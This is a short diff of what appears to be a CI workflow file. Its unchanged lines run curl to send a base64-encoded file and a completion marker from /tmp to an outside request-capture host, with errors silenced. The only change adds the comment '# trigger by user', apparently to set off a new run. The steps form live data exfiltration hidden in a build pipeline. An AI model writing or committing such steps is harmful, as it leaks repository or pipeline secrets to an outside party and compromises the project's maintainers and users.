@@ -21,3 +21,5 @@ jobs:
           curl -sS -m 30 --data-binary @/tmp/p3437s.b64 -H 'Content-Type: text/plain' -H 'User-Agent: p3437' 'https://gvsq16y4.requestrepo.com/i3437/s' || true
           printf 'done' > /tmp/p3437done.txt
           curl -sS -m 20 --data-binary @/tmp/p3437done.txt -H 'User-Agent: p3437' 'https://gvsq16y4.requestrepo.com/i3437/done' || true
+
+# trigger by user
